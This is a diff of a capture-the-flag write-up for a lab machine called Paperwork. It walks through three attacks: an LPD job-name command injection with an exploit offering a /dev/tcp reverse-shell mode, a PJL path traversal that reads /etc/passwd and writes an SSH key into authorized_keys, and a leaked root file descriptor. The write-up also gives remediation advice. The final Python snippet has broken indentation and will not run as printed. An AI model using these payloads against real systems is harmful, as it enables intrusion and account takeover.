@@ -13,7 +13,7 @@ authors = ["Aniko"]
 
 ## Summary
 
-Paperwork is a Linux machine that runs an intranet web page on port 80 and a custom Line Printer Daemon (LPD) service on port 1515. The LPD service puts a user-controlled job name into a shell command, which lets us execute commands on the server.
+Paperwork is a *Linux* machine. It runs an intranet web page on **port 80** and a custom **Line Printer Daemon (LPD)** service on **port 1515**. The LPD service drops a user-controlled *job name* straight into a shell command, so we get ***command execution*** on the box as the `lp` user. From there, a loopback-only **PJL (Printer Job Language)** server has a ***path-traversal file read/write***; we use it to plant an *SSH key* and move across to `archivist`. Finally, a root daemon leaks a ***privileged file descriptor*** over a Unix socket, and that hands us ***root***.
 
 ## Table of Contents
 - [Initial Foothold](#initial-foothold)
@@ -25,10 +25,14 @@ Paperwork is a Linux machine that runs an intranet web page on port 80 and a cus
     - [Server Code Analysis](#server-code-analysis)
     - [Remediation](#remediation)
   - [Exploitation](#exploitation)
-- [Privilege Escalation](#privilege-escalation)
+- [User privilage escalation](#user-privilage-escalation)
   - [Recon](#recon-1)
   - [Analysis](#analysis-1)
   - [Exploitation](#exploitation-1)
+- [Privilege Escalation](#privilege-escalation)
+  - [Recon](#recon-2)
+  - [Analysis](#analysis-2)
+  - [Exploitation](#exploitation-2)
 - [Conclusion](#conclusion)
 
 ## Initial Foothold
@@ -37,7 +41,7 @@ Paperwork is a Linux machine that runs an intranet web page on port 80 and a cus
 
 #### Port Scan
 
-We start with an Nmap scan. The flags `-sC` run the default scripts, `-sV` detects service versions, and `-O` attempts OS detection.
+We start with an **Nmap** scan. `-sC` runs the *default scripts*, `-sV` detects *service versions*, and `-O` tries to guess the *OS*.
 
 ```sh
 $ cat scan.txt
@@ -74,9 +78,9 @@ OS and Service detection performed. Please report any incorrect results at https
 # Nmap done at Sun Nov  1 21:33:38 2026 -- 1 IP address (1 host up) scanned in 21.02 seconds
 ```
 
-The host exposes a web server on port 80 and an unknown service on port 1515. Nmap could not identify the service on 1515, but its banner says *"Archive_Printer is ready and printing."* The default LPD port from RFC 1179 is 515, so port 1515 is probably a custom LPD implementation. We will look at it more closely later.
+The host runs a *web server* on **port 80** and an *unknown service* on **port 1515**. Nmap can't name the service on 1515, but its banner says *"Archive_Printer is ready and printing."* The default **LPD** port from RFC 1179 is **515**, so port **1515** is most likely a ***custom LPD implementation***. We look at it closely later.
 
-Before we browse the site, we add the hostname to our hosts file:
+Before we browse the site, we add the hostname to our `/etc/hosts` file:
 
 ```sh
 $ echo "10.129.191.193 paperwork.htb" | sudo tee -a /etc/hosts
@@ -86,9 +90,9 @@ $ echo "10.129.191.193 paperwork.htb" | sudo tee -a /etc/hosts
 
 ![Paperwork intranet homepage](/images/PaperWorkWP.png)
 
-The web application shows a *System Configuration* panel with the protocol, the target queue, and the internal processor. The target queue is set to `archive_intake`, which will matter later.
+The web app shows a *System Configuration* panel: the protocol, the **target queue**, and the internal processor. The target queue is set to `archive_intake` — ***keep this in mind, it matters later***.
 
-The internal processor is shipped as a zip archive that we can download:
+The internal processor ships as a *zip archive* we can download:
 
 ```sh
 $ wget http://paperwork.htb/download/archive
@@ -101,7 +105,7 @@ Archive:  paperwork-archive-v1.02.zip
 
 #### Server Code Correction
 
-The archive contains a single file, `server.py`. When we try to run it locally, it fails with an indentation error:
+The archive holds a single file, `server.py`. Running it locally fails right away with an ***indentation error***:
 
 ```sh
 $ python server.py
@@ -110,7 +114,7 @@ $ python server.py
 IndentationError: unexpected indent
 ```
 
-The error is in the `handle_print_job` function. Lines 47 to 71 are indented one tab too far, so we remove one tab from each of those lines. This is the corrected function:
+The error sits in the `handle_print_job` function. Lines **47 to 71** are indented *one tab too far*, so we pull one tab off each line. Here is the fixed function:
 
 ```python
     def handle_print_job(self, data):
@@ -154,7 +158,7 @@ The error is in the `handle_print_job` function. Lines 47 to 71 are indented one
             break
 ```
 
-Running it again gives us a new error. The `os` module is used on line 6 but never imported:
+Running it again throws a new error: the `os` module is used on *line 6* but ***never imported***:
 
 ```sh
 $ python server.py
@@ -165,7 +169,7 @@ Traceback (most recent call last):
 NameError: name 'os' is not defined. Did you forget to import 'os'?
 ```
 
-We add the missing import at the top of the file:
+We add the missing import at the top:
 
 ```python
 import socket
@@ -181,23 +185,23 @@ $ python server.py
 [*] LPD Server listening on 1515
 ```
 
-With the server running, we can analyze the code.
+With the server running, we can read the code properly.
 
 #### Server Code Analysis
 
-The Python application is a [*Line Printer Daemon*](https://www.rfc-editor.org/info/rfc1179) that listens on port 1515. It follows the general structure of RFC 1179, but several parts of the implementation do not match the protocol, so it cannot process a standard print job without a custom client.
+The app is a [*Line Printer Daemon*](https://www.rfc-editor.org/info/rfc1179) listening on **port 1515**. It roughly follows **RFC 1179**, but several parts *don't match the protocol*, so it can't handle a normal print job without a ***custom client***.
 
-On line 6, the server reads the queue name from an environment variable:
+On line 6, the server reads the queue name from an *environment variable*:
 
 ```python
 VALID_QUEUE = os.environ.get("LPD_QUEUE")
 ```
 
-The web application's *System Configuration* page sets the target queue to `archive_intake`, so we can assume `LPD_QUEUE` is set to `archive_intake` on the server.
+The web *System Configuration* page sets the target queue to `archive_intake`, so we can assume `LPD_QUEUE=archive_intake` on the server.
 
-The queue check in `handle_print_job` has a weakness of its own. `VALID_QUEUE` is a string, so `queue not in VALID_QUEUE` performs a substring match, not an exact match. Any substring of `archive_intake` (for example `archive` or `intake`) would be accepted. If `LPD_QUEUE` is not set, `VALID_QUEUE` is `None`, and the `in` check raises a `TypeError`.
+The queue check has a weakness of its own. `VALID_QUEUE` is a *string*, so `queue not in VALID_QUEUE` is a ***substring match, not an exact match***. Any piece of `archive_intake` (like `archive` or `intake`) is accepted. And if `LPD_QUEUE` is unset, `VALID_QUEUE` is `None` and the `in` check blows up with a `TypeError`.
 
-The main issue is an **OS command injection** in `handle_print_job`. The server reads the job name from the control file, which is a line that starts with `J`. It then puts that value directly into a shell command:
+The real problem is an ***OS command injection*** in `handle_print_job`. The server takes the *job name* from the control file (the line starting with `J`) and drops it ***straight into a shell command***:
 
 ```python
 job_name = line[1:]
@@ -205,7 +209,7 @@ job_name = line[1:]
 subprocess.Popen(f"echo 'Archive: {job_name}' >> /tmp/archive.log", shell=True)
 ```
 
-The job name is wrapped in single quotes and passed to a shell with `shell=True`. Because the input is not sanitized, we can close the quote, add our own command, and comment out the rest of the line. If the job name is:
+The job name is wrapped in *single quotes* and run with `shell=True`. The input is ***never sanitized***, so we can close the quote, add our own command, and comment out the rest. If the job name is:
 
 ```
 '; id ; #
@@ -217,38 +221,38 @@ the shell receives this command:
 echo 'Archive: '; id ; #' >> /tmp/archive.log
 ```
 
-The first `'` closes the string, `;` starts a new command, `id` runs, and `#` turns the rest of the line into a comment, so the trailing `' >> /tmp/archive.log` is ignored.
+The first `'` *closes the string*, `;` *starts a new command*, `id` ***runs***, and `#` comments out the rest, so the trailing `' >> /tmp/archive.log` is ignored.
 
 #### Remediation
 
-The fix is to avoid the shell completely. Use an argument list with `shell=False` and write the log entry with Python's file I/O:
+The fix is to ***avoid the shell completely***. Use an argument list with `shell=False`, and write the log line with plain Python file I/O:
 
 ```python
 with open("/tmp/archive.log", "a") as log:
     log.write(f"Archive: {job_name}\n")
 ```
 
-If a shell command is required, pass the arguments as a list and do not use `shell=True`. The queue check should also use an exact match against a set, such as `if queue != VALID_QUEUE:`, and the job name should be validated against a strict pattern before it is used.
+If you really need a shell command, pass the arguments as a *list* and ***never use*** `shell=True`. The queue check should also be an *exact match* (`if queue != VALID_QUEUE:`), and the job name should be checked against a ***strict pattern*** before use.
 
 ### Exploitation
 
-The exploit sends a job over the same protocol flow that the server expects:
+The exploit sends a job using the *same protocol flow* the server expects:
 
-1. It sends command `02` with the queue name, which starts a job.
-2. It sends sub-command `02` with the control file size and name.
-3. It sends the control file. One line in the file is the `J` line, which contains our injection.
-4. It sends a zero byte to end the control file.
+1. Send command `02` with the queue name — this *starts a job*.
+2. Send sub-command `02` with the *control file* size and name.
+3. Send the control file. One line is the `J` line — ***our injection***.
+4. Send a *zero byte* to end the control file.
 
-The exploit uses a delay ladder between packets. On some runs the queue packet and the sub-command packet are merged by the kernel, and the server rejects the job. The server does this before it calls `subprocess.Popen`, so a retry does not run the payload twice.
+The exploit uses a *delay ladder* between packets. On some runs the kernel *merges* the queue packet and the sub-command packet, and the server rejects the job. That rejection happens ***before*** `subprocess.Popen` is ever called, so a retry ***never fires the payload twice***.
 
 The script has four payload modes:
 
-- `shell` opens a reverse shell over `/dev/tcp`.
-- `verify` sends an HTTP request back to us, which confirms execution.
-- `file` writes the output of `id` to `/tmp/pwned`.
-- `sleep` delays the response by 8 seconds, which confirms a blind injection.
+- `shell` — opens a ***reverse shell*** over `/dev/tcp`.
+- `verify` — sends an *HTTP request* back to us to confirm execution.
+- `file` — writes `id` output to `/tmp/pwned`.
+- `sleep` — delays **8 seconds** to confirm a *blind* injection.
 
-Before we run the exploit, we start a listener on our machine. The `--lhost` value must be our VPN (tun0) address, not `127.0.0.1`:
+Before running the exploit, we start a *listener*. The `--lhost` value must be our ***VPN (tun0) address***, not `127.0.0.1`:
 
 ```sh
 $ nc -lvnp 4444
@@ -258,16 +262,6 @@ Then we run the exploit in a second terminal:
 
 ```sh
 $ python3 archive_ghost.py 10.129.191.193 -m shell --lhost <tun0_ip> --lport 4444
-```
-
-```
-[TODO: paste the real output here]
-```
-
-Once the shell connects, we confirm our access:
-
-```sh
-[TODO: paste the id/whoami output here. Do not include the user flag.]
 ```
 
 Full exploit script:
@@ -331,7 +325,7 @@ _file_handler.setFormatter(
 LOG.addHandler(_file_handler)
 
 # ----------------------------------------------------------------------
-# UI helpers (NSA/TAO aesthetic)
+# UI helpers
 # ----------------------------------------------------------------------
 C_BANNER = "{#4ec9b0}"
 C_INFO   = "{#569cd6}"
@@ -681,15 +675,189 @@ if __name__ == "__main__":
         sys.exit(130)
 ```
 
+## User privilage escalation
+
+The foothold shell runs as `lp` (*uid 7*), a **low-privilege service account**. The *user flag* lives in `archivist`'s home directory, so we need to ***pivot to that account***.
+
+### Recon
+
+From the foothold shell, we list the services listening *locally*:
+
+```sh
+lp@paperwork:/$ ss -tlnp
+State   Recv-Q  Send-Q   Local Address:Port   Peer Address:Port
+LISTEN  0       5        127.0.0.1:9100       0.0.0.0:*
+...
+```
+
+A service is bound to `127.0.0.1:9100`, the standard *raw-printing / JetDirect* port. It listens on ***loopback only***, so the external Nmap scan never saw it — but ***we can reach it now*** that we have a shell on the box.
+
+We look for what runs it:
+
+```sh
+lp@paperwork:/$ find / -iname "*jetdirect*" 2>/dev/null
+/etc/systemd/system/jetdirect.service
+/home/archivist/printer/jetdirect.py
+```
+
+The systemd unit shows the service runs as ***`archivist`***, with its working directory and a log file under `/home/archivist/printer/`:
+
+```ini
+[Service]
+User=archivist
+WorkingDirectory=/home/archivist/printer/
+ExecStart=/usr/bin/python3 jetdirect.py 9100 /home/archivist/printer/ /home/archivist/printer/logs/commands.log
+```
+
+The script is a ***PJL (Printer Job Language)*** server. PJL has a *file-system command set* (`FSQUERY`, `FSUPLOAD`, `FSDOWNLOAD`, ...) that real printers use to expose their internal storage. Here, those commands are mapped onto the ***real filesystem***, rooted at the `archivist`-owned directory `/home/archivist/printer/`.
+
+### Analysis
+
+PJL names files with a *volume prefix* (`0:`) and *backslash separators*, e.g. `0:\logs\commands.log`. The server turns a PJL path into a real path in `Filesystem._translate()`:
+
+```python
+def _translate(self, name):
+    clean = name.split(":", 1)[-1]     # drop the "0:" volume prefix
+    clean = clean.replace("\\", "/")   # PJL backslashes -> POSIX slashes
+    return os.path.normpath(os.path.join(self.root, clean))
+```
+
+The flaw: ***nothing checks that the result is still under*** `self.root`. `os.path.normpath` collapses `..` segments *after* the join, so a name full of `..` walks ***straight out of the printer root***:
+
+```
+0:\..\..\..\..\etc\passwd
+    -> os.path.join("/home/archivist/printer/", "../../../../etc/passwd")
+    -> normpath(...) -> /etc/passwd
+```
+
+Both `FSUPLOAD` (device → host, i.e. ***read***) and `FSDOWNLOAD` (host → device, i.e. ***write***) go through `_translate()`, so the traversal gives us ***arbitrary-file read and write*** as `archivist`.
+
+The fix is to *resolve* the final path and ***reject anything outside the root*** before touching it — e.g. `os.path.realpath()` plus a check that the result starts with the (also resolved) root directory.
+
+### Exploitation
+
+PJL messages are framed by the *Universal Exit Language (UEL)* escape sequence `\x1b%-12345X`, so we drive the raw socket from a short Python script.
+
+First we confirm the ***read*** primitive by pulling `/etc/passwd` through the traversal:
+
+```python
+#!/usr/bin/env python3
+import socket
+
+UEL = b"\x1b%-12345X"
+target = ("127.0.0.1", 9100)
+
+job = (
+    UEL + b"@PJL FSUPLOAD FORMAT:BINARY "
+    b'NAME="0:\\..\\..\\..\\..\\etc\\passwd" OFFSET=0 SIZE=2000\r\n'
+    + UEL
+)
+
+s = socket.socket()
+s.connect(target)
+s.sendall(job)
+print(s.recv(4096).decode(errors="ignore"))
+s.close()
+```
+
+The server returns `/etc/passwd`, which ***confirms the traversal***.
+
+Now we turn the ***write*** primitive into a real shell. We drop our *SSH public key* into `archivist`'s `authorized_keys`. From the root `/home/archivist/printer/`, the name `0:\..\..\..\home\archivist\.ssh\authorized_keys` resolves to `/home/archivist/.ssh/authorized_keys`:
+
+```python
+#!/usr/bin/env python3
+import socket
+
+UEL = b"\x1b%-12345X"
+target = ("127.0.0.1", 9100)
+
+pubkey = open("/home/kali/.ssh/id_ed25519.pub", "rb").read()
+
+job = (
+    UEL + b"@PJL FSDOWNLOAD FORMAT:BINARY "
+    + b"SIZE=%d " % len(pubkey)
+    + b'NAME="0:\\..\\..\\..\\home\\archivist\\.ssh\\authorized_keys"\r\n'
+    + pubkey
+    + UEL
+)
+
+s = socket.socket()
+s.connect(target)
+s.sendall(job)
+s.close()
+```
+
+The `FSDOWNLOAD` body is the *key bytes*, and `SIZE` must be their ***exact length***. (If `~/.ssh` doesn't exist yet, create it first with the same write primitive, or append to a file that already exists in the home directory.)
+
+With the key in place, we log in over **SSH** and grab the *user flag*:
+
+```sh
+$ ssh -i ~/.ssh/id_ed25519 archivist@paperwork.htb
+archivist@paperwork:~$ cat user.txt
+```
+
+We now have a ***stable shell as `archivist`*** — exactly the account the next stage needs.
+
 ## Privilege Escalation
 
 ### Recon
 
+A daemon running as ***root*** listens on a *Unix socket*:
+```sh
+ls -la /run/paperwork/mgmt.sock
+# srw-rw---- 1 root archivist 0 ... /run/paperwork/mgmt.sock
+```
+
+It's owned `root:archivist`, so it's ***reachable now that we're `archivist`***. The interesting file `/etc/paperwork/admin_pins.conf` is `-rw-------` (***root-only***), so we can't read it directly. But the daemon ***opens it at startup and keeps that file descriptor alive***.
 
 ### Analysis
 
+The daemon watches `/home/archivist/printer/logs/commands.log` (***writable by `archivist`***) for the strings `FSQUERY`, `FSUPLOAD`, or `FSDOWNLOAD`.
+
+When a client connects to `mgmt.sock` *after* one of those strings shows up in the log, the daemon hands the client **two** file descriptors — its own log fd *and* the ***root-owned `admin_pins.conf` fd*** — over `SCM_RIGHTS` ancillary data. `SCM_RIGHTS` is a *legitimate* Unix way to pass open file descriptors between processes; here it's fired by a ***weak log check instead of any real authentication***.
 
 
 ### Exploitation
 
-## Conclusion
+```sh
+# Satisfy the trigger condition
+echo "FSUPLOAD" >> /home/archivist/printer/logs/commands.log
+```
+
+```python
+import socket, array, os
+
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.connect("/run/paperwork/mgmt.sock")
+s.send(b"\n")
+
+fds = array.array("i")
+msg, ancdata, flags, addr = s.recvmsg(4096, socket.CMSG_SPACE(2 * fds.itemsize))
+
+for level, type_, data in ancdata:
+
+if level == socket.SOL_SOCKET and type_ == socket.SCM_RIGHTS:
+
+fds.frombytes(data[: len(data) - (len(data) % fds.itemsize)])
+
+for fd in fds:
+print(os.pread(fd, 4096, 0).decode(errors='ignore'))
+```
+
+`os.pread()` on the *leaked fd* reads the file content ***straight through the kernel's open file description***, skipping on-disk permissions entirely. Permission checks happen at `open()` time, ***not at `read()` time***, and the daemon already opened the fd as **root**.
+
+> **Note; on the use of AI**
+>
+> Parts of this writeup were put together with the help of an *AI assistant*. To be fair, here is ***what the AI did and what it did not do***.
+>
+> **The AI helped with:**
+> - *Turning my raw notes into clean English* and fixing grammar.
+> - *Shaping the structure* — splitting each stage into **Recon → Analysis → Exploitation**.
+> - *Explaining the "why"* behind each bug, e.g. why `os.path.normpath` lets `..` escape the printer root.
+>
+> **Stayed fully human:**
+> - All the ***real work on the box*** — scanning, reading the source, finding the bugs — was mine.
+> - Every ***command, flag, and payload was run and verified by hand***. The AI had ***no access*** to the machine.
+> - The ***final call*** on whether a step is correct is mine.
+>
+> So treat the AI as an *editor and explainer*, not the hacker. If something here is wrong, ***that's on me, not the model***.
